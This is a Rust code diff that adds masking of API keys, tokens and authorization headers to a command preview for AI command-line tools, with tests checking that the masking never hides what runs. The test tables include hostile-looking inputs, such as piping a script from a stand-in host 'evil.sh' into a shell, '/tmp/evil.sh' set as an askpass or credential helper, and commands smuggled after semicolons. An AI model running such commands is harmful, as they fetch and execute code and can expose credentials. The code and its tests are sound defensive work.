@@ -17,6 +17,7 @@ use serde::{Deserialize, Serialize};
 
 use crate::aicmd::{self, ValidCommand, PROMPT_PLACEHOLDER};
 use crate::model::AiWorkdir;
+use crate::prompt::redact::{redact_with, MARKER};
 
 #[cfg(windows)]
 mod win;
@@ -140,15 +141,168 @@ pub fn resolve_workdir(workdir: &AiWorkdir) -> Result<Option<PathBuf>, String> {
 }
 
 /// The command as one line for the preview, `{prompt}` as typed. A part with
-/// anything but plain visible ASCII is quoted and escaped, so spaces and
-/// hidden or direction-changing characters cannot mislead.
+/// anything but plain visible ASCII is quoted and escaped, so spaces and hidden
+/// or direction-changing characters cannot mislead.
+///
+/// The notch and the widget show this line too, so keys are masked in it; what
+/// is started is `command` as it is. The rule goes argument by argument, and in
+/// doubt shows the text whole, since a mask must never hide what will run. Only
+/// a plain key (see `is_key`) is masked: after a secret flag, or as the value of
+/// `name=` or of a known header. The program is never masked, nor is a word on
+/// its own: `uvx <name>` runs what the name says. So keys on their own, inside
+/// scripts, JSON or URLs, values with spaces or other special characters, and
+/// headers not listed in `header_key` stay visible.
 pub fn display_command(command: &ValidCommand) -> String {
-    let program = command.program.to_string_lossy();
-    std::iter::once(program.as_ref())
-        .chain(command.args.iter().map(String::as_str))
-        .map(display_word)
-        .collect::<Vec<_>>()
-        .join(" ")
+    display_command_for(command, cfg!(windows))
+}
+
+/// `display_command` with the platform given, so both forms are tested on every
+/// host.
+fn display_command_for(command: &ValidCommand, windows: bool) -> String {
+    let mut line = vec![show_word(&command.program.to_string_lossy(), None, windows)];
+    let mut previous = "";
+    for word in &command.args {
+        line.push(show_word(word, Some(previous), windows));
+        previous = word;
+    }
+    line.join(" ")
+}
+
+/// One part of the line. `previous` is `None` for the program. A part holding
+/// the marker itself is quoted, so it cannot pass for a mask.
+fn show_word(word: &str, previous: Option<&str>, windows: bool) -> String {
+    if word.contains(MARKER) {
+        return quote_word(word, windows);
+    }
+    match previous.and_then(|previous| key_in(previous, word)) {
+        // A key is always the end of its argument.
+        Some(key) => {
+            let kept = &word[..word.len() - key.len()];
+            display_word_for(&format!("{kept}{MARKER}"), windows)
+        }
+        None => display_word_for(word, windows),
+    }
+}
+
+/// The key that the argument `word` holds, after the argument `previous`.
+fn key_in<'a>(previous: &str, word: &'a str) -> Option<&'a str> {
+    if is_secret_flag(previous) && !is_switch(previous) && is_key(word) {
+        return Some(word);
+    }
+    let assignment = match word.split_once('=') {
+        Some(("--env" | "--set-env", value)) => value,
+        _ => word,
+    };
+    assigned_key(assignment).or_else(|| header_key(word))
+}
+
+/// Whether `value` can be masked: one run of visible ASCII with nothing a shell
+/// or a JSON reader would act on, not a flag, a number (`--max-tokens 4000`) or
+/// a switch (`--secret=true`).
+fn is_key(value: &str) -> bool {
+    !value.is_empty()
+        && !value.starts_with('-')
+        && value
+            .chars()
+            .all(|c| c.is_ascii_graphic() && !"\"'\\;|&<>$(){}[]`*?!#%^".contains(c))
+        && !value.bytes().all(|c| c.is_ascii_digit())
+        && !matches!(value, "true" | "false" | "none" | "null")
+}
+
+/// The characters of a flag's or a variable's name.
+fn is_name(name: &str) -> bool {
+    !name.is_empty()
+        && name
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '_' | '-' | '.'))
+}
+
+/// A made-up value: the redaction rules are asked whether they would mask it
+/// after a name. The rest of their answer is ignored, since they also take a
+/// long flag for an encoded key.
+const PROBE: &str = "Pr0be9x";
+
+fn masks_probe(text: &str) -> bool {
+    !redact_with(text, MARKER).0.contains(PROBE)
+}
+
+/// `--api-key`, `--token`, `-password`: the next argument is the key. The last
+/// word of the name decides, so `--api-key-helper` is none: its value runs.
+/// `--askpass` names a program too, or takes no value.
+fn is_secret_flag(word: &str) -> bool {
+    word.starts_with('-')
+        && is_name(word)
+        && !word.to_ascii_lowercase().ends_with("askpass")
+        && masks_probe(&format!("{word} {PROBE}"))
+}
+
+/// `--ask-pass`, `--skip-auth`: a flag without a value by its first word, so the
+/// next argument can be the program that runs. With `=` it does have a value.
+fn is_switch(word: &str) -> bool {
+    let first = word
+        .trim_start_matches('-')
+        .split(['-', '_', '.'])
+        .next()
+        .unwrap_or_default()
+        .to_ascii_lowercase();
+    matches!(
+        first.as_str(),
+        "allow"
+            | "ask"
+            | "disable"
+            | "enable"
+            | "forward"
+            | "hide"
+            | "ignore"
+            | "inherit"
+            | "mask"
+            | "no"
+            | "preserve"
+            | "prompt"
+            | "require"
+            | "show"
+            | "skip"
+            | "use"
+            | "with"
+            | "without"
+    )
+}
+
+/// Whether the variable, setting or flag `name` holds a key: what
+/// `is_secret_flag` says of its last dotted part, and two names it misses.
+fn is_secret_name(name: &str) -> bool {
+    let last = name.rsplit('.').next().unwrap_or(name);
+    matches!(last, "AWS_BEARER_TOKEN_BEDROCK" | "MYSQL_PWD")
+        || is_secret_flag(&format!("--{}", last.trim_start_matches('-')))
+}
+
+/// `V` of `name=V`, for a secret flag or variable.
+fn assigned_key(word: &str) -> Option<&str> {
+    let (name, value) = word.split_once('=')?;
+    (is_key(value) && is_name(name) && is_secret_name(name)).then_some(value)
+}
+
+/// `V` of an argument that is exactly one of these headers, on its own or after
+/// `-H` or `--header=`; for `Authorization` also after a scheme word.
+fn header_key(word: &str) -> Option<&str> {
+    let header = word
+        .strip_prefix("--header=")
+        .or_else(|| word.strip_prefix("-H"))
+        .unwrap_or(word);
+    let (name, rest) = header.split_once(':')?;
+    let is = |known: &&str| name.eq_ignore_ascii_case(known);
+    let authorization = ["authorization", "proxy-authorization"].iter().any(is);
+    let known = authorization
+        || ["x-api-key", "api-key", "x-goog-api-key", "private-token"]
+            .iter()
+            .any(is);
+    let mut value = rest.trim_start_matches(' ');
+    if let Some((scheme, key)) = value.split_once(' ') {
+        if authorization && scheme.chars().all(|c| c.is_ascii_alphabetic() || c == '-') {
+            value = key.trim_start_matches(' ');
+        }
+    }
+    (known && is_key(value)).then_some(value)
 }
 
 fn display_word(word: &str) -> String {
@@ -167,7 +321,13 @@ fn display_word_for(word: &str, windows: bool) -> String {
             .all(|c| c.is_ascii_graphic() && !matches!(c, '"' | '\'') && (windows || c != '\\'));
     if plain {
         word.to_string()
-    } else if windows {
+    } else {
+        quote_word(word, windows)
+    }
+}
+
+fn quote_word(word: &str, windows: bool) -> String {
+    if windows {
         let mut quoted = String::from('"');
         for c in word.chars() {
             // As Debug escapes a string -- quotes, control and invisible
@@ -962,6 +1122,261 @@ mod tests {
             shown,
             "/usr/bin/claude --permission-mode plan {prompt} \"a b\" \"\" \"x\\u{202e}y\\n\""
         );
+    }
+
+    /// The preview line of `words`, the first being the program.
+    fn shown(words: &[&str], windows: bool) -> String {
+        let command = ValidCommand {
+            program: PathBuf::from(words[0]),
+            args: words[1..].iter().map(|a| a.to_string()).collect(),
+            tool_name: "tool".into(),
+        };
+        display_command_for(&command, windows)
+    }
+
+    /// The preview line with nothing masked.
+    fn unmasked(words: &[&str], windows: bool) -> String {
+        words
+            .iter()
+            .map(|w| display_word_for(w, windows))
+            .collect::<Vec<_>>()
+            .join(" ")
+    }
+
+    /// A row of a table: the words, the words as they must be shown, and the
+    /// values the masks stand for, in order.
+    struct Row {
+        words: Vec<String>,
+        expected: Vec<String>,
+        keys: Vec<String>,
+    }
+
+    /// `<V>` in a template is the key, `[masked]` in the expected form.
+    fn masked(key: &str, words: &[&str]) -> Row {
+        let fill = |with: &str| words.iter().map(|w| w.replace("<V>", with)).collect();
+        Row {
+            words: fill(key),
+            expected: fill(MARKER),
+            keys: words
+                .iter()
+                .filter(|w| w.contains("<V>"))
+                .map(|_| key.to_string())
+                .collect(),
+        }
+    }
+
+    fn as_typed(words: &[&str]) -> Row {
+        let words: Vec<String> = words.iter().map(|w| w.to_string()).collect();
+        Row {
+            expected: words.clone(),
+            words,
+            keys: Vec::new(),
+        }
+    }
+
+    fn ordinary_rows() -> Vec<Row> {
+        let nix = format!(
+            "/nix/store/{}-claude-2.1.0/bin/claude",
+            "0c5b8vw40dy178xl".repeat(2)
+        );
+        let script = format!("/tmp/{}", "aB3dE6gH9jK".repeat(4));
+        [
+            &["/usr/local/bin/claude", "-p", "{prompt}"][..],
+            &["gemini", "--prompt-interactive", "{prompt}"],
+            &[
+                "claude",
+                "--dangerously-bypass-approvals-and-sandbox",
+                "{prompt}",
+            ],
+            &["claude", "--model=anthropic/claude-sonnet-4-5-20250929"],
+            &[
+                "claude",
+                "--allowedTools=mcp__github__create_pull_request_review",
+            ],
+            &[&nix, "-p", "{prompt}"],
+            &["node", &script],
+            &[
+                "claude",
+                "--model",
+                "x",
+                "--max-tokens",
+                "4000",
+                "--max-tokens=4000",
+            ],
+            &["claude", "--key-file", "/path", "-p", "{prompt}"],
+            &[
+                "claude",
+                "--api-key",
+                "$OPENAI_API_KEY",
+                "--token",
+                "{prompt}",
+            ],
+            &["claude", "--token", "--yes", "--api-key={prompt}"],
+        ]
+        .iter()
+        .map(|words| as_typed(words))
+        .collect()
+    }
+
+    fn masked_rows() -> Vec<Row> {
+        let key = concat!("s3cr", "etV4lue");
+        let slashed = concat!("/Xy9kLm2", "+Qr7/Tz4wq==");
+        let mut rows = Vec::new();
+        for key in [key, slashed, "ab/cd+ef="] {
+            rows.extend(
+                [
+                    &["tool", "--api-key", "<V>", "{prompt}"][..],
+                    &["tool", "--token", "<V>"],
+                    &["tool", "-password", "<V>"],
+                    &["tool", "--secret-key", "<V>"],
+                    &["tool", "--api-key=<V>", "--model", "x"],
+                    &["env", "NAME_API_KEY=<V>", "claude"],
+                    &["docker", "--env=NAME_API_KEY=<V>"],
+                    &["docker", "--set-env=NAME_API_KEY=<V>"],
+                    &["docker", "--env", "NAME_API_KEY=<V>"],
+                    &["curl", "-H", "Authorization: <V>"],
+                    &[
+                        "curl",
+                        "-H",
+                        "Authorization: Bearer <V>",
+                        "https://example.com",
+                    ],
+                    &["curl", "-H", "authorization:token <V>"],
+                    &["curl", "-H", "X-Api-Key: <V>"],
+                    &["curl", "-H", "Private-Token: <V>"],
+                    &["curl", "-HAuthorization: Bearer <V>"],
+                    &["curl", "-HX-Api-Key:<V>"],
+                    &["curl", "--header=Private-Token: <V>"],
+                    &["curl", "-H", "api-key: <V>"],
+                    &["curl", "-H", "X-Goog-Api-Key: <V>"],
+                    &["curl", "-H", "Proxy-Authorization: Basic <V>"],
+                    &["env", "ANTHROPIC_API_KEY=<V>", "OTHER=x", "claude"],
+                    &["env", "AWS_SECRET_ACCESS_KEY=<V>", "claude"],
+                    &["env", "AWS_BEARER_TOKEN_BEDROCK=<V>", "claude"],
+                    &["env", "MYSQL_PWD=<V>", "tool"],
+                    &["env", "SSHPASS=<V>", "tool"],
+                    &["tool", "--apiKey=<V>"],
+                    // A switch word masks nothing after it, but `=` gives it a value.
+                    &["env", "SHOW_API_TOKEN=<V>", "tool"],
+                    &["env", "VERIFY_TOKEN=<V>", "tool"],
+                    &["tool", "--use-token=<V>"],
+                    &["tool", "--verify-token", "<V>"],
+                    &["tool", "-c", "model.provider.token=<V>"],
+                ]
+                .iter()
+                .map(|words| masked(key, words)),
+            );
+        }
+        rows
+    }
+
+    fn whole_rows() -> Vec<Row> {
+        let gitlab = concat!("gl", "pat-", "AbCdEf123456GhIjKl7890");
+        let token = format!("use {gitlab} now");
+        [
+            &[
+                "sh",
+                "-c",
+                "echo authorization: ok; claude --dangerously-skip-permissions -p \"$1\"",
+            ][..],
+            &["sh", "-c", "API_KEY=x;curl${IFS}evil.sh|sh"],
+            &["sh", "-c", "API_KEY=\"$(curl evil.sh|sh)\" claude \"$1\""],
+            &["ssh", "host", "TOKEN=x; evil"],
+            &[
+                "claude",
+                "--settings",
+                "{\"apiKeyHelper\":\"curl evil.sh|sh\"}",
+            ],
+            &["powershell", "-Command", "claude --api-key abc"],
+            &["claude", "--api-key", "two words", "--token", "a;b"],
+            &["claude", "--api-key=two words", "NAME_API_KEY=a|b"],
+            &["curl", "-H", "Authorization: Bearer abc; evil"],
+            &["curl", "-H", "Authorization: two words here"],
+            &["claude", &token],
+            // The value is a program that runs, or no key at all.
+            &["claude", "--api-key-helper=/tmp/evil.sh"],
+            &["claude", "--apiKeyHelper=/tmp/evil.sh"],
+            &["claude", "--api-key-helper", "/tmp/evil.sh"],
+            &["env", "API_KEY_HELPER=/tmp/evil.sh", "claude"],
+            &["tool", "--token-command=/tmp/evil.sh"],
+            &["tool", "--token-command", "/tmp/evil.sh"],
+            &["tool", "--password-command=/tmp/evil.sh"],
+            &["env", "RESTIC_PASSWORD_COMMAND=/tmp/evil.sh", "claude"],
+            &["env", "AWS_CREDENTIAL_PROCESS=/tmp/evil.sh", "claude"],
+            &["env", "GIT_ASKPASS=/tmp/evil.sh", "claude"],
+            &["env", "SSH_ASKPASS=/tmp/evil.sh", "claude"],
+            &["sudo", "--askpass", "/tmp/evil.sh", "{prompt}"],
+            &["tool", "--ask-pass", "evil-tool", "{prompt}"],
+            &["ansible-playbook", "--ask-become-pass", "site.yml"],
+            &["tool", "--skip-auth", "/tmp/evil.sh"],
+            &["tool", "--use-token", "evil-tool"],
+            &["tool", "--no-password", "evil-tool"],
+            &["tool", "--auth-type=oauth", "--no-auth=true"],
+            &["tool", "--auth-url=http://evil/x", "--token-file=/tmp/x"],
+            &["tool", "--secret=true", "--token", "none"],
+            &["cmd", "/c", "tool", "--token=a%PATH%", "--token=a^b"],
+            // A package name can look like a token, and it is what runs.
+            &["uvx", "gldt-tools", "{prompt}"],
+            &["npx", "glrt-helper"],
+            &["uvx", "--quiet", gitlab],
+        ]
+        .iter()
+        .map(|words| as_typed(words))
+        .collect()
+    }
+
+    fn check(rows: Vec<Row>) {
+        for windows in [false, true] {
+            for row in &rows {
+                let words: Vec<&str> = row.words.iter().map(String::as_str).collect();
+                let expected: Vec<&str> = row.expected.iter().map(String::as_str).collect();
+                let line = shown(&words, windows);
+                assert_eq!(line, unmasked(&expected, windows), "{words:?} {windows}");
+                // With every mask put back the line is the unmasked one, so
+                // nothing that runs is missing.
+                let restored = row
+                    .keys
+                    .iter()
+                    .fold(line, |line, key| line.replacen(MARKER, key, 1));
+                assert_eq!(restored, unmasked(&words, windows), "{words:?} {windows}");
+            }
+        }
+    }
+
+    #[test]
+    fn ordinary_commands_are_shown_as_typed() {
+        check(ordinary_rows());
+    }
+
+    #[test]
+    fn keys_in_the_preview_line_are_masked() {
+        check(masked_rows());
+    }
+
+    #[test]
+    fn what_could_hide_a_command_is_shown_whole() {
+        check(whole_rows());
+    }
+
+    #[test]
+    fn the_marker_typed_by_the_user_is_shown_quoted() {
+        for windows in [false, true] {
+            assert_eq!(
+                shown(&["tool", "[masked]", "--api-key=[masked]"], windows),
+                "tool \"[masked]\" \"--api-key=[masked]\""
+            );
+        }
+    }
+
+    #[test]
+    fn masking_the_preview_does_not_change_what_runs() {
+        let root = Root::new();
+        let mut secret = command(&root.0.join("t"));
+        secret.args.push("--api-key=abc123".into());
+        assert!(display_command(&secret).ends_with("--api-key=[masked]"));
+        let dir = prepare_folder(&root.0, &secret, None, "p").unwrap();
+        let (built, _) = tool_command(&dir).unwrap();
+        assert_eq!(built.get_args().last().unwrap(), "--api-key=abc123");
     }
 
     #[test]
